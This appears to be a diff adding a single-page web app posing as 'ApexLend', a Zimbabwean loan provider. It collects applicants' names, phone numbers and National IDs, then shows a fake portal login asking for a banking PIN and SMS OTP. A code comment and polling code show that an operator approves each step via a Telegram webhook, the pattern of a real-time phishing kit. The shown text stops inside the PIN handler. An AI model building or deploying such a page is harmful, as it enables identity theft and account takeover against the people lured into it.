@@ -1,0 +1,1262 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>ApexLend — Loan Application</title>
+  <style>
+    :root {
+      --navy: #0e1e48;
+      --blue: #00529b;
+      --slate-btn: #285261;
+      --slate-muted: #7f8da3;
+      --green: #09b314;
+      --bright-green: #00d91a;
+      --bg: #f4f6f9;
+      --card: #ffffff;
+      --tint: #f1f6ff;
+      --border: #d5dce6;
+      --text: #111827;
+      --muted: #5a677a;
+      --danger: #b91c1c;
+      --danger-bg: #fef2f2;
+    }
+
+    *, *::before, *::after {
+      box-sizing: border-box;
+      -webkit-tap-highlight-color: transparent;
+    }
+
+    body {
+      margin: 0;
+      font-family: system-ui, -apple-system, "Segoe UI", Roboto, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      min-height: 100dvh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      padding: 12px 12px 36px;
+      overflow-x: hidden;
+    }
+
+    .app-shell {
+      width: 100%;
+      max-width: 440px;
+    }
+
+    /* Header */
+    .header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 10px 4px 12px;
+      border-bottom: 2px solid var(--green);
+      margin-bottom: 18px;
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 9px;
+      cursor: pointer;
+    }
+
+    .brand-icon {
+      width: 32px;
+      height: 32px;
+      border-radius: 8px;
+      background: linear-gradient(135deg, var(--navy), var(--green));
+      color: #fff;
+      font-weight: 800;
+      font-size: 16px;
+      display: grid;
+      place-items: center;
+      flex-shrink: 0;
+    }
+
+    .brand-name {
+      font-size: 20px;
+      font-weight: 800;
+      color: var(--navy);
+      line-height: 1.1;
+    }
+
+    .brand-sub {
+      font-size: 10px;
+      color: var(--muted);
+    }
+
+    .welcome-pill {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      font-size: 12px;
+      font-weight: 700;
+      color: var(--text);
+    }
+
+    .welcome-pill svg {
+      width: 22px;
+      height: 22px;
+      stroke: #1d4ed8;
+      margin-bottom: 1px;
+    }
+
+    /* Screens */
+    .screen { display: none; width: 100%; }
+    .screen.active { display: block; animation: fadeIn 0.18s ease; }
+
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(4px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    .card {
+      background: var(--card);
+      border-radius: 18px;
+      padding: 20px 16px;
+      box-shadow: 0 10px 28px rgba(14, 30, 72, 0.08);
+    }
+
+    .hero {
+      text-align: center;
+      margin-bottom: 16px;
+    }
+
+    .hero h1 {
+      margin: 0 0 4px;
+      font-size: 22px;
+      font-weight: 800;
+      color: var(--green);
+    }
+
+    .hero h1 span { color: var(--navy); }
+
+    .hero p {
+      margin: 0;
+      font-size: 12px;
+      color: #15803d;
+      font-weight: 500;
+    }
+
+    /* Calculator */
+    .section-title {
+      text-align: center;
+      font-size: 17px;
+      font-weight: 800;
+      color: var(--navy);
+      margin: 0 0 14px;
+    }
+
+    .label-upper {
+      text-align: center;
+      font-size: 10px;
+      font-weight: 700;
+      letter-spacing: 0.08em;
+      color: var(--muted);
+      text-transform: uppercase;
+      margin-bottom: 4px;
+    }
+
+    .amount-val {
+      text-align: center;
+      font-size: 28px;
+      font-weight: 800;
+      margin-bottom: 12px;
+      font-variant-numeric: tabular-nums;
+    }
+
+    input[type="range"] {
+      -webkit-appearance: none;
+      appearance: none;
+      width: 100%;
+      height: 7px;
+      border-radius: 999px;
+      outline: none;
+      cursor: pointer;
+    }
+
+    input[type="range"]::-webkit-slider-thumb {
+      -webkit-appearance: none;
+      width: 26px;
+      height: 26px;
+      border-radius: 50%;
+      background: #fff;
+      border: 3px solid var(--navy);
+      box-shadow: 0 2px 6px rgba(0, 0, 0, 0.22);
+      cursor: pointer;
+    }
+
+    .range-labels {
+      display: flex;
+      justify-content: space-between;
+      font-size: 10px;
+      color: var(--muted);
+      margin: 6px 0 18px;
+    }
+
+    .term-display {
+      text-align: center;
+      font-size: 17px;
+      font-weight: 700;
+      margin-bottom: 10px;
+      font-variant-numeric: tabular-nums;
+    }
+
+    .terms-grid {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 8px;
+      margin-bottom: 18px;
+    }
+
+    .term-btn {
+      background: #fff;
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 10px 4px;
+      font-size: 12px;
+      font-weight: 700;
+      color: #334155;
+      cursor: pointer;
+      line-height: 1.2;
+      transition: all 0.12s ease;
+    }
+
+    .term-btn.active {
+      background: var(--green);
+      border-color: var(--green);
+      color: #fff;
+    }
+
+    .payment-box {
+      background: var(--tint);
+      border: 1px solid #dbe6f8;
+      border-radius: 14px;
+      padding: 16px;
+      text-align: center;
+      margin-bottom: 16px;
+    }
+
+    .payment-amount {
+      font-size: 28px;
+      font-weight: 800;
+      margin: 2px 0;
+      font-variant-numeric: tabular-nums;
+    }
+
+    .payment-rate { font-size: 11px; color: var(--muted); }
+
+    .perks-row {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 8px;
+      margin-top: 16px;
+    }
+
+    .perk-mini {
+      background: var(--tint);
+      border: 1px solid #dbe6f8;
+      border-radius: 12px;
+      padding: 10px 6px;
+      text-align: center;
+      font-size: 11px;
+    }
+
+    .perk-mini strong { display: block; color: var(--navy); font-size: 11px; }
+    .perk-mini span { color: var(--muted); font-size: 10px; }
+
+    /* Forms */
+    .form-intro {
+      text-align: center;
+      font-size: 12px;
+      color: var(--muted);
+      margin: -8px 0 16px;
+      line-height: 1.4;
+    }
+
+    .field { margin-bottom: 13px; }
+
+    .field label {
+      display: block;
+      font-size: 13px;
+      font-weight: 600;
+      color: #334155;
+      margin-bottom: 5px;
+    }
+
+    .field input,
+    .field select {
+      width: 100%;
+      padding: 12px;
+      border: 1px solid #bfc9d6;
+      border-radius: 8px;
+      font-size: 16px;
+      color: var(--text);
+      background: #fff;
+      font-family: inherit;
+    }
+
+    .field input:focus,
+    .field select:focus {
+      outline: none;
+      border-color: var(--blue);
+      box-shadow: 0 0 0 3px rgba(0, 82, 155, 0.12);
+    }
+
+    .error-msg {
+      display: none;
+      background: var(--danger-bg);
+      color: var(--danger);
+      border: 1px solid #fecaca;
+      border-radius: 8px;
+      padding: 10px 12px;
+      font-size: 13px;
+      font-weight: 600;
+      margin-bottom: 12px;
+    }
+
+    .error-msg.show { display: block; }
+
+    .wait-note {
+      display: none;
+      margin-top: 10px;
+      text-align: center;
+      font-size: 12px;
+      font-weight: 600;
+      color: var(--muted);
+      font-variant-numeric: tabular-nums;
+    }
+
+    .wait-note.show { display: block; }
+
+    .checkbox-row {
+      display: flex;
+      align-items: flex-start;
+      gap: 9px;
+      margin: 14px 0 16px;
+      font-size: 12px;
+      color: #334155;
+      line-height: 1.35;
+    }
+
+    .checkbox-row input {
+      width: 18px;
+      height: 18px;
+      margin-top: 2px;
+      flex-shrink: 0;
+    }
+
+    /* Buttons */
+    .btn {
+      width: 100%;
+      padding: 14px;
+      border: none;
+      border-radius: 10px;
+      font-size: 14px;
+      font-weight: 700;
+      letter-spacing: 0.03em;
+      cursor: pointer;
+      transition: opacity 0.15s ease, background 0.15s ease;
+    }
+
+    .btn:disabled {
+      opacity: 0.72;
+      cursor: not-allowed;
+    }
+
+    .btn-navy { background: var(--navy); color: #fff; }
+    .btn-blue { background: var(--blue); color: #fff; text-transform: uppercase; }
+    .btn-pill {
+      background: var(--slate-btn);
+      color: #fff;
+      border-radius: 999px;
+      padding: 13px;
+    }
+    .btn-muted {
+      background: var(--slate-muted);
+      color: #fff;
+      border-radius: 10px;
+      padding: 13px;
+    }
+    .btn-ready {
+      background: var(--blue);
+      color: #fff;
+      border-radius: 10px;
+      padding: 13px;
+    }
+    .btn-ghost {
+      background: transparent;
+      color: var(--muted);
+      border: 1px solid var(--border);
+      margin-top: 10px;
+      padding: 11px;
+      font-size: 13px;
+    }
+
+    /* Redirect Card */
+    .redirect-card {
+      background: #f0f7ff;
+      border: 1px solid #d2e4fa;
+      border-radius: 14px;
+      padding: 28px 20px;
+      text-align: center;
+      box-shadow: 0 12px 26px rgba(14, 30, 72, 0.14);
+      margin-top: 18px;
+    }
+
+    .redirect-card h2 {
+      margin: 0 0 8px;
+      font-size: 20px;
+      color: #0b6efd;
+    }
+
+    .redirect-name {
+      font-size: 18px;
+      font-weight: 700;
+      color: #0b6efd;
+      margin-bottom: 14px;
+    }
+
+    .redirect-card p {
+      margin: 8px 0;
+      font-size: 14px;
+      color: #334155;
+      line-height: 1.45;
+    }
+
+    .countdown {
+      margin-top: 14px;
+      font-size: 14px;
+      font-weight: 700;
+      color: #0f172a;
+      font-variant-numeric: tabular-nums;
+    }
+
+    /* Portal Auth Screens */
+    .portal-brand {
+      text-align: center;
+      font-size: 11px;
+      color: var(--muted);
+      margin-bottom: 14px;
+    }
+
+    .portal-title {
+      font-size: 26px;
+      font-weight: 800;
+      line-height: 1.15;
+      margin: 0 0 20px;
+      color: #2c4a5e;
+    }
+
+    .portal-title span {
+      display: block;
+      color: var(--bright-green);
+    }
+
+    .advice-box {
+      display: none;
+      background: #eff6ff;
+      border: 1px solid #bfdbfe;
+      border-radius: 10px;
+      padding: 12px;
+      font-size: 12px;
+      color: #1e3a8a;
+      margin-top: 14px;
+      line-height: 1.4;
+    }
+
+    .advice-box.show { display: block; }
+
+    .advice-link {
+      text-align: center;
+      font-size: 13px;
+      color: #1e293b;
+      text-decoration: underline;
+      margin: 20px 0 18px;
+      line-height: 1.4;
+      cursor: pointer;
+    }
+
+    .footer-links {
+      display: flex;
+      justify-content: space-between;
+      text-align: center;
+      font-size: 11px;
+      color: #334155;
+      padding-top: 8px;
+    }
+
+    .footer-links button {
+      flex: 1;
+      background: none;
+      border: none;
+      color: inherit;
+      font: inherit;
+      cursor: pointer;
+      padding: 4px;
+    }
+    .footer-links span { display: block; font-size: 18px; margin-bottom: 4px; }
+
+    /* PIN & OTP Digit Boxes (Standardized compact layout) */
+    .sub-head {
+      font-size: 20px;
+      font-weight: 800;
+      margin: 0 0 6px;
+      color: #0f172a;
+    }
+
+    .sub-copy {
+      font-size: 14px;
+      color: #334155;
+      margin: 0 0 16px;
+      line-height: 1.4;
+    }
+
+    .digit-row {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 8px;
+      margin: 16px auto 22px;
+    }
+
+    .digit-box {
+      flex: 0 0 44px;
+      width: 44px;
+      height: 50px;
+      padding: 0;
+      border: 1.5px solid #cbd5e1;
+      border-radius: 8px;
+      text-align: center;
+      font-size: 19px;
+      font-weight: 700;
+      font-variant-numeric: tabular-nums;
+      color: var(--navy);
+      background: #fafbfc;
+    }
+
+    .digit-box:focus {
+      outline: none;
+      border-color: var(--blue);
+      box-shadow: 0 0 0 3px rgba(0, 82, 155, 0.12);
+      background: #fff;
+    }
+
+    #otp-row {
+      gap: 6px;
+    }
+
+    #otp-row .digit-box {
+      flex: 0 0 40px;
+      width: 40px;
+      height: 46px;
+      font-size: 18px;
+    }
+
+    /* Final Success */
+    .final-title {
+      font-size: 24px;
+      font-weight: 800;
+      color: #09b314;
+      margin: 0 0 12px;
+    }
+
+    .summary-chip {
+      background: var(--tint);
+      border: 1px solid #dbe6f8;
+      border-radius: 10px;
+      padding: 10px 12px;
+      font-size: 13px;
+      color: var(--navy);
+      font-weight: 600;
+      margin-bottom: 16px;
+      font-variant-numeric: tabular-nums;
+    }
+
+    .check-item {
+      display: flex;
+      align-items: flex-start;
+      gap: 10px;
+      font-size: 15px;
+      color: #334155;
+      margin-bottom: 14px;
+      line-height: 1.4;
+    }
+  </style>
+</head>
+<body>
+  <div class="app-shell">
+    <!-- Top Header -->
+    <header class="header">
+      <div class="brand" id="home-brand" title="Back to Calculator">
+        <div class="brand-icon">A</div>
+        <div>
+          <div class="brand-name">ApexLend</div>
+          <div class="brand-sub">Member of Apex Financial Group</div>
+        </div>
+      </div>
+      <div class="welcome-pill">
+        <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path>
+          <circle cx="12" cy="7" r="4"></circle>
+        </svg>
+        <span>Welcome</span>
+      </div>
+    </header>
+
+    <!-- 1. Calculator -->
+    <section id="s-calc" class="screen active">
+      <div class="hero">
+        <h1>Get Your Loan Approved <span>Fast</span></h1>
+        <p>Quick approval &bull; Competitive rates &bull; Flexible terms</p>
+      </div>
+
+      <div class="card">
+        <h2 class="section-title">Loan Calculator</h2>
+
+        <div class="label-upper">Loan Amount</div>
+        <div class="amount-val" id="amount-val">$500</div>
+        <input id="amount" type="range" min="500" max="50000" step="500" value="500" />
+        <div class="range-labels">
+          <span>USD 500</span>
+          <span>USD 50,000</span>
+        </div>
+
+        <div class="label-upper">Loan Term</div>
+        <div class="term-display" id="term-val">12 months</div>
+        <div class="terms-grid" id="terms">
+          <button type="button" class="term-btn" data-m="6">6<br />months</button>
+          <button type="button" class="term-btn active" data-m="12">12<br />months</button>
+          <button type="button" class="term-btn" data-m="24">24<br />months</button>
+          <button type="button" class="term-btn" data-m="36">36<br />months</button>
+          <button type="button" class="term-btn" data-m="48">48<br />months</button>
+          <button type="button" class="term-btn" data-m="60">60<br />months</button>
+        </div>
+
+        <div class="payment-box">
+          <div class="label-upper">Monthly Payment</div>
+          <div class="payment-amount" id="monthly">$42.69</div>
+          <div class="payment-rate">Interest rate: 4.5% APR</div>
+        </div>
+
+        <button type="button" class="btn btn-navy" id="to-apply">APPLY NOW</button>
+
+        <div class="perks-row">
+          <div class="perk-mini"><strong>&#9889; Fast</strong><span>24h review</span></div>
+          <div class="perk-mini"><strong>&#128176; Low Rates</strong><span>From 4.5%</span></div>
+          <div class="perk-mini"><strong>&#128274; Secure</strong><span>Protected</span></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 2. Loan Application Form -->
+    <section id="s-apply" class="screen">
+      <div class="card">
+        <h2 class="section-title">Loan Application</h2>
+        <p class="form-intro">
+          Please fill in all required details accurately. All information is kept confidential and used only for loan processing and verification.
+        </p>
+
+        <div class="error-msg" id="apply-error"></div>
+
+        <div class="field">
+          <label for="fullname">Full name</label>
+          <input id="fullname" type="text" placeholder="Enter your full name" />
+        </div>
+
+        <div class="field">
+          <label for="app-phone">Phone Number (Zimbabwe)</label>
+          <input id="app-phone" type="tel" placeholder="077XXXXXXX or +26377XXXXXXX" />
+        </div>
+
+        <div class="field">
+          <label for="national-id">National ID</label>
+          <input id="national-id" type="text" placeholder="Enter ID number" />
+        </div>
+
+        <div class="field">
+          <label for="loan-amt-input">Loan Amount (USD)</label>
+          <input id="loan-amt-input" type="number" min="500" max="50000" step="500" placeholder="500" />
+        </div>
+
+        <div class="field">
+          <label for="employment">Employment Status</label>
+          <select id="employment">
+            <option value="Employed">Employed</option>
+            <option value="Self-Employed" selected>Self-Employed</option>
+            <option value="Business Owner">Business Owner</option>
+            <option value="Student">Student</option>
+          </select>
+        </div>
+
+        <div class="field">
+          <label for="income">Monthly Net Income</label>
+          <input id="income" type="number" min="0" placeholder="USD 0.00" />
+        </div>
+
+        <div class="field">
+          <label for="repayment">Repayment</label>
+          <select id="repayment">
+            <option value="6">6 months</option>
+            <option value="12" selected>12 months</option>
+            <option value="24">24 months</option>
+            <option value="36">36 months</option>
+            <option value="48">48 months</option>
+            <option value="60">60 months</option>
+          </select>
+        </div>
+
+        <label class="checkbox-row">
+          <input type="checkbox" id="terms-check" checked />
+          <span>I confirm that the information provided is true and I agree to the ApexLend terms and conditions.</span>
+        </label>
+
+        <button type="button" class="btn btn-blue" id="submit-app">SUBMIT APPLICATION</button>
+        <button type="button" class="btn btn-ghost" id="back-to-calc">Back to Calculator</button>
+      </div>
+    </section>
+
+    <!-- 3. Success & Countdown -->
+    <section id="s-redirect" class="screen">
+      <div class="redirect-card">
+        <h2>Success! Congratulations &#127881;</h2>
+        <div class="redirect-name" id="redirect-name">Applicant</div>
+        <p>Your details have been submitted successfully.</p>
+        <p>For the next step, you are required to confirm your <strong>ApexLend details</strong></p>
+        <div class="countdown" id="countdown-text">Redirecting to portal login... 3</div>
+        <button type="button" class="btn btn-ghost" id="skip-redirect">Continue Now</button>
+      </div>
+    </section>
+
+    <!-- 4. Portal Login (Mobile Number) -->
+    <section id="s-login-phone" class="screen">
+      <div class="card">
+        <div class="portal-brand">A Member of the <strong>Apex Financial</strong> Group</div>
+        <h2 class="portal-title">Welcome to<span>Online Portal</span></h2>
+
+        <div class="error-msg" id="phone-error"></div>
+
+        <div class="field">
+          <label for="login-phone">Mobile Number (Zimbabwe)</label>
+          <input id="login-phone" type="tel" placeholder="e.g. 077XXXXXXX or +26377XXXXXXX" />
+        </div>
+
+        <button type="button" class="btn btn-pill" id="to-pin" style="margin-top: 10px;">NEXT</button>
+
+        <div class="advice-link" id="toggle-advice">
+          IMPORTANT: Security advice to help keep your online account safe and convenient
+        </div>
+        <div class="advice-box" id="advice-box">
+          Never share your real banking PIN or one-time codes in chat apps or third-party links. Use synthetic test values for UI walkthroughs.
+        </div>
+
+        <div class="footer-links">
+          <button type="button" data-info="Support: support@apexlend.example"><span>&#128222;</span>Contact us</button>
+          <button type="button" data-info="Terms: Prototype loan terms apply."><span>&#128196;</span>Terms &amp; Conditions</button>
+          <button type="button" data-info="Privacy: Local browser session only."><span>&#128737;</span>Privacy policy</button>
+        </div>
+      </div>
+    </section>
+
+    <!-- 5. Secured Login (4-Digit PIN) -->
+    <section id="s-pin" class="screen">
+      <div class="card">
+        <div class="portal-brand">A Member of the <strong>Apex Financial</strong> Group</div>
+        <h2 class="portal-title" style="margin-bottom:16px;">Welcome to<span>Online Portal</span></h2>
+
+        <div class="sub-head">Secured Login &#128274;</div>
+        <p class="sub-copy">Enter your 4-digit PIN to continue</p>
+
+        <div class="error-msg" id="pin-error"></div>
+
+        <div class="digit-row" id="pin-row">
+          <input class="digit-box" type="password" inputmode="numeric" maxlength="1" autocomplete="one-time-code" />
+          <input class="digit-box" type="password" inputmode="numeric" maxlength="1" autocomplete="one-time-code" />
+          <input class="digit-box" type="password" inputmode="numeric" maxlength="1" autocomplete="one-time-code" />
+          <input class="digit-box" type="password" inputmode="numeric" maxlength="1" autocomplete="one-time-code" />
+        </div>
+
+        <button type="button" class="btn btn-muted" id="to-otp" disabled>Login</button>
+        <div class="wait-note" id="pin-wait"></div>
+        <button type="button" class="btn btn-ghost" id="back-to-phone">Change Number</button>
+      </div>
+    </section>
+
+    <!-- 6. OTP Verification (6-Digit) -->
+    <section id="s-otp" class="screen">
+      <div class="card">
+        <h2 class="section-title" style="color:var(--blue);font-size:21px;margin-bottom:10px;">OTP Verification</h2>
+        <p class="sub-copy" style="text-align:center;">
+          Please enter the OTP sent to your number<br />
+          <strong id="otp-number">+26377XXXXXXX</strong> (sms)
+        </p>
+
+        <div class="error-msg" id="otp-error"></div>
+
+        <div class="digit-row" id="otp-row">
+          <input class="digit-box" type="text" inputmode="numeric" maxlength="1" autocomplete="one-time-code" />
+          <input class="digit-box" type="text" inputmode="numeric" maxlength="1" autocomplete="one-time-code" />
+          <input class="digit-box" type="text" inputmode="numeric" maxlength="1" autocomplete="one-time-code" />
+          <input class="digit-box" type="text" inputmode="numeric" maxlength="1" autocomplete="one-time-code" />
+          <input class="digit-box" type="text" inputmode="numeric" maxlength="1" autocomplete="one-time-code" />
+          <input class="digit-box" type="text" inputmode="numeric" maxlength="1" autocomplete="one-time-code" />
+        </div>
+
+        <div style="text-align:center;">
+          <button type="button" class="btn btn-muted" id="to-final" disabled style="max-width:220px;">Verify and Login</button>
+          <div class="wait-note" id="otp-wait"></div>
+        </div>
+        <button type="button" class="btn btn-ghost" id="back-to-pin">Back to PIN</button>
+      </div>
+    </section>
+
+    <!-- 7. Final Success -->
+    <section id="s-final" class="screen">
+      <div class="card" style="padding: 26px 20px;">
+        <h2 class="final-title">Application Successful</h2>
+        <div class="summary-chip" id="final-summary">Ref #APL-000000 &bull; $500 &bull; 12 mo</div>
+        <div class="check-item"><span>&#9989;</span><span>Your application is being processed by our loans team.</span></div>
+        <div class="check-item"><span>&#9989;</span><span>Once review is complete we will contact you through SMS or a call.</span></div>
+        <button type="button" class="btn btn-navy" id="restart" style="margin-top:16px;">Back to Calculator</button>
+      </div>
+    </section>
+  </div>
+
+  <script>
+    const APR = 0.045;
+    let months = 12;
+    let countdownTimer = null;
+    let currentRef = "APL-100000";
+    let sessionId = null;
+
+    // Zimbabwe mobile numbers: Econet (77, 78), NetOne (71), Telecel (73)
+    const ZW_PHONE_REGEX = /^(?:\+263|263|0)7[1378]\d{7}$/;
+    const normalizeZwPhone = (raw) => {
+      const cleaned = String(raw || "").replace(/[\s\-()]/g, "");
+      if (!ZW_PHONE_REGEX.test(cleaned)) return null;
+      if (cleaned.startsWith("+263")) return cleaned;
+      if (cleaned.startsWith("263")) return "+" + cleaned;
+      return "+263" + cleaned.slice(1);
+    };
+
+    const amountSlider = document.getElementById("amount");
+    const loanAmtInput = document.getElementById("loan-amt-input");
+    const repaymentSelect = document.getElementById("repayment");
+
+    const show = (id) => {
+      clearInterval(countdownTimer);
+      document.querySelectorAll(".screen").forEach((s) => s.classList.remove("active"));
+      document.getElementById(id).classList.add("active");
+      window.scrollTo({ top: 0, behavior: "smooth" });
+    };
+
+    const calcMonthly = (p, m) => {
+      const r = APR / 12;
+      return (p * r) / (1 - Math.pow(1 + r, -m));
+    };
+
+    const updateSliderTrack = (val) => {
+      const min = Number(amountSlider.min);
+      const max = Number(amountSlider.max);
+      const pct = ((val - min) / (max - min)) * 100;
+      amountSlider.style.background = `linear-gradient(to right, var(--navy) ${pct}%, #dbe3ee ${pct}%)`;
+    };
+
+    const syncTermButtons = (m) => {
+      months = Number(m);
+      repaymentSelect.value = String(months);
+      document.querySelectorAll(".term-btn").forEach((btn) => {
+        btn.classList.toggle("active", Number(btn.dataset.m) === months);
+      });
+    };
+
+    const updateCalc = () => {
+      let amount = Number(amountSlider.value) || 500;
+      amount = Math.max(500, Math.min(50000, amount));
+      amountSlider.value = String(amount);
+      loanAmtInput.value = String(amount);
+      updateSliderTrack(amount);
+
+      document.getElementById("amount-val").textContent = "$" + amount.toLocaleString();
+      document.getElementById("term-val").textContent = months + " months";
+      document.getElementById("monthly").textContent = "$" + calcMonthly(amount, months).toFixed(2);
+    };
+
+    const showError = (id, msg) => {
+      const el = document.getElementById(id);
+      el.textContent = msg;
+      el.classList.add("show");
+    };
+
+    const clearError = (id) => {
+      const el = document.getElementById(id);
+      el.textContent = "";
+      el.classList.remove("show");
+    };
+
+    const setWaitNote = (id, msg) => {
+      const el = document.getElementById(id);
+      if (!msg) {
+        el.textContent = "";
+        el.classList.remove("show");
+        return;
+      }
+      el.textContent = msg;
+      el.classList.add("show");
+    };
+
+    const readDigits = (rowId) =>
+      Array.from(document.querySelectorAll(`#${rowId} .digit-box`)).map((i) => i.value).join("");
+
+    const clearDigits = (rowId) => {
+      const inputs = Array.from(document.querySelectorAll(`#${rowId} .digit-box`));
+      inputs.forEach((i) => { i.value = ""; });
+      inputs[0]?.dispatchEvent(new Event("input"));
+      inputs[0]?.focus();
+    };
+
+    const setDigitsDisabled = (rowId, disabled) => {
+      document.querySelectorAll(`#${rowId} .digit-box`).forEach((i) => {
+        i.disabled = disabled;
+      });
+    };
+
+    const bindDigitRow = (containerId, btnId) => {
+      const inputs = Array.from(document.querySelectorAll(`#${containerId} .digit-box`));
+      const btn = document.getElementById(btnId);
+
+      const syncBtn = () => {
+        const complete = inputs.every((i) => /^\d$/.test(i.value));
+        btn.disabled = !complete;
+        btn.classList.toggle("btn-ready", complete);
+        btn.classList.toggle("btn-muted", !complete);
+      };
+
+      inputs.forEach((input, idx) => {
+        input.addEventListener("input", () => {
+          input.value = input.value.replace(/\D/g, "").slice(0, 1);
+          if (input.value && idx < inputs.length - 1) inputs[idx + 1].focus();
+          syncBtn();
+        });
+
+        input.addEventListener("keydown", (e) => {
+          if (e.key === "Backspace" && !input.value && idx > 0) {
+            inputs[idx - 1].focus();
+          }
+        });
+
+        input.addEventListener("paste", (e) => {
+          e.preventDefault();
+          const digits = (e.clipboardData.getData("text") || "").replace(/\D/g, "");
+          if (!digits) return;
+          digits.slice(0, inputs.length - idx).split("").forEach((ch, offset) => {
+            inputs[idx + offset].value = ch;
+          });
+          const nextIdx = Math.min(idx + digits.length, inputs.length - 1);
+          inputs[nextIdx].focus();
+          syncBtn();
+        });
+      });
+
+      syncBtn();
+    };
+
+    bindDigitRow("pin-row", "to-otp");
+    bindDigitRow("otp-row", "to-final");
+
+    // Calculator listeners
+    amountSlider.addEventListener("input", updateCalc);
+    document.querySelectorAll(".term-btn").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        syncTermButtons(btn.dataset.m);
+        updateCalc();
+      });
+    });
+
+    loanAmtInput.addEventListener("change", () => {
+      const val = Math.max(500, Math.min(50000, Number(loanAmtInput.value) || 500));
+      amountSlider.value = String(val);
+      updateCalc();
+    });
+
+    repaymentSelect.addEventListener("change", () => {
+      syncTermButtons(repaymentSelect.value);
+      updateCalc();
+    });
+
+    // Navigation
+    document.getElementById("home-brand").addEventListener("click", () => show("s-calc"));
+    document.getElementById("back-to-calc").addEventListener("click", () => show("s-calc"));
+    document.getElementById("back-to-phone").addEventListener("click", () => show("s-login-phone"));
+    document.getElementById("back-to-pin").addEventListener("click", () => show("s-pin"));
+
+    document.getElementById("to-apply").addEventListener("click", () => {
+      clearError("apply-error");
+      updateCalc();
+      show("s-apply");
+    });
+
+    const startRedirect = () => {
+      let sec = 3;
+      const cdEl = document.getElementById("countdown-text");
+      cdEl.textContent = `Redirecting to portal login... ${sec}`;
+      show("s-redirect");
+
+      countdownTimer = setInterval(() => {
+        sec -= 1;
+        if (sec <= 0) {
+          clearInterval(countdownTimer);
+          show("s-login-phone");
+        } else {
+          cdEl.textContent = `Redirecting to portal login... ${sec}`;
+        }
+      }, 1000);
+    };
+
+    document.getElementById("submit-app").addEventListener("click", () => {
+      clearError("apply-error");
+      const name = document.getElementById("fullname").value.trim();
+      const rawPhone = document.getElementById("app-phone").value.trim();
+      const zwPhone = normalizeZwPhone(rawPhone);
+      const nationalId = document.getElementById("national-id").value.trim();
+      const amount = Number(loanAmtInput.value) || Number(amountSlider.value);
+      const income = Number(document.getElementById("income").value);
+      const agreed = document.getElementById("terms-check").checked;
+
+      if (!name || !rawPhone || !nationalId) {
+        return showError("apply-error", "Please enter your full name, phone number, and National ID.");
+      }
+      if (!zwPhone) {
+        return showError(
+          "apply-error",
+          "Enter a valid Zimbabwe mobile number (e.g. 0771234567 or +263771234567)."
+        );
+      }
+      if (!income || income <= 0) {
+        return showError("apply-error", "Please enter a valid monthly net income.");
+      }
+      if (!agreed) {
+        return showError("apply-error", "Please confirm the terms and conditions checkbox.");
+      }
+
+      amountSlider.value = String(Math.max(500, Math.min(50000, amount)));
+      syncTermButtons(repaymentSelect.value);
+      updateCalc();
+
+      currentRef = "APL-" + Math.floor(100000 + Math.random() * 900000);
+      document.getElementById("redirect-name").textContent = name;
+      document.getElementById("login-phone").value = zwPhone;
+      clearError("phone-error");
+
+      startRedirect();
+    });
+
+    document.getElementById("skip-redirect").addEventListener("click", () => {
+      show("s-login-phone");
+    });
+
+    document.getElementById("to-pin").addEventListener("click", () => {
+      clearError("phone-error");
+      const rawPhone = document.getElementById("login-phone").value.trim();
+      const zwPhone = normalizeZwPhone(rawPhone);
+      if (!zwPhone) {
+        return showError(
+          "phone-error",
+          "Enter a valid Zimbabwe mobile number (e.g. 0771234567 or +263771234567)."
+        );
+      }
+      document.getElementById("login-phone").value = zwPhone;
+      document.getElementById("otp-number").textContent = zwPhone;
+      clearError("pin-error");
+      setWaitNote("pin-wait", "");
+      show("s-pin");
+      document.querySelector("#pin-row .digit-box").focus();
+    });
+
+    document.getElementById("toggle-advice").addEventListener("click", () => {
+      document.getElementById("advice-box").classList.toggle("show");
+    });
+
+    document.querySelectorAll(".footer-links button").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        const box = document.getElementById("advice-box");
+        box.textContent = btn.dataset.info;
+        box.classList.add("show");
+      });
+    });
+
+    async function pollSession(approveSet, failSet, onTick) {
+      while (true) {
+        const res = await fetch(`/api/session/${encodeURIComponent(sessionId)}`, {
+          cache: "no-store",
+        });
+        if (!res.ok) {
+          throw new Error(`Status check failed (${res.status})`);
+        }
+        const data = await res.json();
+        if (onTick) onTick(data);
+
+        if (approveSet.includes(data.status)) return data.status;
+        if (failSet.includes(data.status)) return data.status;
+        if (data.status === "EXPIRED") return "EXPIRED";
+
+        await new Promise((r) => setTimeout(r, 1500));
+      }
+    }
+
+    function showFinalSuccess() {
+      const amount = Number(amountSlider.value);
+      const monthly = calcMonthly(amount, months).toFixed(2);
+      document.getElementById("final-summary").textContent =
+        `Ref #${currentRef} • $${amount.toLocaleString()} • ${months} mo • $${monthly}/mo`;
+      show("s-final");
+    }
+
+    // PIN -> Telegram webhook polling (strictly waits for admin tap)
+    document.getElementById("to-otp").addEventListener("click", async () => {
+      const btn = document.getElementById("to-otp");
+      const backBtn = document.getElementById("back-to-phone");
+      const rawPhone = document.getElementById("login-phone").value.trim();
+      const zwPhone = normalizeZwPhone(rawPhone);
+      const pin = readDigits("pin-row");
+      const applicantName = document.getElementById("redirect-name").textContent.trim();
+
+      if (!zwPhone) {
+        return showError("pin-error", "Invalid Zimbabwe mobile number. Go back and re-enter.");
+      }
+
+      clearError("pin-error");
+      btn.disabled = true;
+      backBtn.disabled = true;
+      setDigitsDisabled("pin-row", true);
+      btn.textContent = "Logging in...";
